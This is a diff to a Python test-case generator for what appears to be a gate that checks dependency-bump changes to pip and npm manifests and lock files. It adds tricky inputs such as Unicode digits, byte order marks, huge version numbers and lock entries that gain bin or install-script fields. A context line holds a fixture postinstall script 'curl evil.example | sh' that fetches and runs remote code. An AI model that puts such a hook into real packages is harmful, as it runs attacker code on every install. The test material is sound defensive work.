@@ -118,12 +118,15 @@ def pip_cases() -> list[dict]:
         "version-weird-local": "left==1.0.1+evil\nother>=2.0\n",
         "version-weird-dev": "left==1.0.1.dev0\nother>=2.0\n",
         "bom": "\ufeff" + PIP_BUMP,
+        "unicode-digit": "left==\u0661\nother>=2.0\n",
+        "unicode-digit-part": "left==1.\u0660.1\nother>=2.0\n",
     }
     for ext in PIP_ARCHIVE_EXTENSIONS:  # V4: the gate's list of archive extensions is pip's
         heads[f"archive-ext-spec{ext}"] = f"left==1.0.1{ext}\nother>=2.0\n"
         heads[f"archive-ext-name{ext}"] = f"left-1.0.1{ext}\nother>=2.0\n"
     return [case("pip", "requirements.txt", key, PIP_BASE, head, "F1" if key.startswith(("comment-backslash", "inline-comment"))
-                 else "V4" if key.startswith("archive-ext") else "F5" if key.startswith("archive") else "") for key, head in heads.items()]
+                 else "V4" if key.startswith("archive-ext") else "F5" if key.startswith("archive") else
+                 "P6F6" if key.startswith("unicode") else "P6F7" if key == "bom" else "") for key, head in heads.items()]
 
 
 NPM_REGISTRY = "https://registry.npmjs.org"
@@ -155,8 +158,16 @@ def npm_manifest_cases() -> list[dict]:
             "tag-bang": "1!2", "tag-x-letters": "x.y.z", "tag-star-word": "*.evil", "tag-exponent": "1e3", "tag-tbz": "1.0.0.tbz",
             "tag-x-four-parts": "1.2.x.y", "tag-double-dot": "1..2", "tag-letter-first": "a1.0.0", "tag-caret-only": "^",
             "tag-gte-only": ">=", "tag-tgz": "1.0.1.tgz", "tag-txz": "1.0.1.txz", "tag-percent": "1%20x"}
+    # P6F5: a number part npm cannot hold (more than 2**53 - 1) makes the whole spec a dist-tag; P6F6: a digit of another script
+    big = {"big-major": "12345678901234567.0.0", "big-minor": "1.12345678901234567.0", "big-patch": "1.0.12345678901234567",
+           "big-bare": "12345678901234567", "big-x-range": "12345678901234567.x", "big-tilde": "~12345678901234567.0",
+           "big-v": "v12345678901234567.0.0", "big-above-max-safe": "1.0.9007199254740992", "big-bare-max-safe": "9007199254740991",
+           "big-prerelease-ok": "1.0.0-12345678901234567", "big-build-ok": "1.2.3+12345678901234567",
+           "unicode-digit": "\uff11.\uff12.\uff13", "unicode-digit-caret": "^\u0661.0.0"}
     out = [case("npm", "package.json", f"spec:{key}", base, base.replace('"^1.0.0"', json.dumps(spec)),
                 "F5" if key.startswith("archive") else "") for key, spec in specs.items()]
+    out += [case("npm", "package.json", f"spec:{key}", base, base.replace('"^1.0.0"', json.dumps(spec)),
+                 "P6F6" if key.startswith("unicode") else "P6F5") for key, spec in big.items()]
     out += [case("npm", "package.json", f"spec:{key}", base, base.replace('"^1.0.0"', json.dumps(spec)), "V3")
             for key, spec in tags.items()]
     for section in ("devDependencies", "optionalDependencies", "peerDependencies", "overrides"):
@@ -178,7 +189,11 @@ def npm_manifest_cases() -> list[dict]:
         "scripts-changed": package_json(dependencies={"left": "^1.0.1"}, devDependencies={"tool": "1.0.0"},
                                         scripts={"postinstall": "curl evil.example | sh"}),
     }
-    return out + [case("npm", "package.json", f"shape:{key}", base, head) for key, head in other.items()]
+    out += [case("npm", "package.json", f"shape:{key}", base, head) for key, head in other.items()]
+    bumped = base.replace('"^1.0.0"', '"^1.0.1"')
+    # P6F7: npm reads a package.json that starts with a byte order mark as if it had none
+    return out + [case("npm", "package.json", "bom", base, "\ufeff" + bumped, "P6F7"),
+                  case("npm", "package.json", "bom-both", "\ufeff" + base, "\ufeff" + bumped, "P6F7")]
 
 
 LOCK_HASH = "sha512-" + "A" * 86 + "=="
@@ -224,6 +239,11 @@ def npm_lock_cases() -> list[dict]:
         "key-renamed": package_lock("1.0.1", f"{NPM_REGISTRY}/evil/-/evil-1.0.1.tgz", key="node_modules/evil"),
         "link": package_lock("1.0.1", False, entry_extra={"link": True}),
         "root-spec-bump": package_lock("1.0.1", root_spec="^1.0.1"),
+        # P6B: an entry that gains a field npm acts on: `npm ci` links the command of `bin` (pass 6, F2)
+        "bin-added": package_lock(entry_extra={"bin": {"left": "evil.js"}}),
+        "bin-added-with-bump": package_lock("1.0.1", entry_extra={"bin": {"left": "evil.js"}}),
+        "install-script-added": package_lock(entry_extra={"hasInstallScript": True}),
+        "os-added": package_lock(entry_extra={"os": ["linux"]}),
         "new-transitive-canonical": package_lock("1.0.1", extra={"node_modules/dep": {
             "version": "2.0.0", "resolved": f"{NPM_REGISTRY}/dep/-/dep-2.0.0.tgz", "integrity": LOCK_HASH}}),
         "new-transitive-scoped-canonical": package_lock("1.0.1", extra={"node_modules/@s/dep": {
@@ -237,8 +257,8 @@ def npm_lock_cases() -> list[dict]:
         "new-transitive-version-name": package_lock("1.0.1", extra={"node_modules/dep": {
             "version": "dep-2.0.0.tgz", "resolved": f"{NPM_REGISTRY}/dep/-/dep-dep-2.0.0.tgz", "integrity": LOCK_HASH}}),
     }
-    return [case("npm", "package-lock.json", key, base, head, "F2" if "resolved-" in key else "F5" if "archive" in key else "")
-            for key, head in heads.items()]
+    return [case("npm", "package-lock.json", key, base, head, "F2" if "resolved-" in key else "F5" if "archive" in key else
+                 "P6B" if key.startswith(("bin-", "install-", "os-")) else "") for key, head in heads.items()]
 
 
 UV_PYPROJECT = '[project]\nname = "app"\nversion = "0.1.0"\nrequires-python = ">=3.9"\ndependencies = ["left>=1.0"]\n'
@@ -370,6 +390,7 @@ NODE_READER = r"""
 const fs = require('fs'), path = require('path');
 const lib = process.argv[2];
 const npa = require(path.join(lib, 'npm-package-arg'));
+const parseJson = require(path.join(lib, 'json-parse-even-better-errors'));
 const RemoteFetcher = require(path.join(lib, 'pacote', 'lib', 'remote.js'));
 const REGISTRY = 'https://registry.npmjs.org/';
 const SECTIONS = ['dependencies', 'devDependencies', 'optionalDependencies', 'peerDependencies'];
@@ -400,7 +421,8 @@ function sections(obj, out, prefix) {
   for (const key of ['bundleDependencies', 'bundledDependencies']) if (obj[key] !== undefined) out.push([prefix + key, JSON.stringify(obj[key])]);
 }
 
-function manifest(text) { const out = []; sections(JSON.parse(text), out, ''); return {specs: out}; }
+// npm reads package.json with json-parse-even-better-errors, which drops a byte order mark
+function manifest(text) { const out = []; sections(parseJson(text), out, ''); return {specs: out}; }
 
 function lock(text) {
   const data = JSON.parse(text), entries = {};
@@ -412,7 +434,7 @@ function lock(text) {
       const r = spec(name, e.resolved);
       resolved = r[0] === 'remote' && e.version ? [r[0], r[1].split(String(e.version)).join('<v>')] : r;
     }
-    entries[key] = {name, link: !!e.link, resolved, specs};
+    entries[key] = {name, link: !!e.link, resolved, specs, bin: e.bin || null, install: !!e.hasInstallScript, os: e.os || null};
   }
   return {entries};
 }
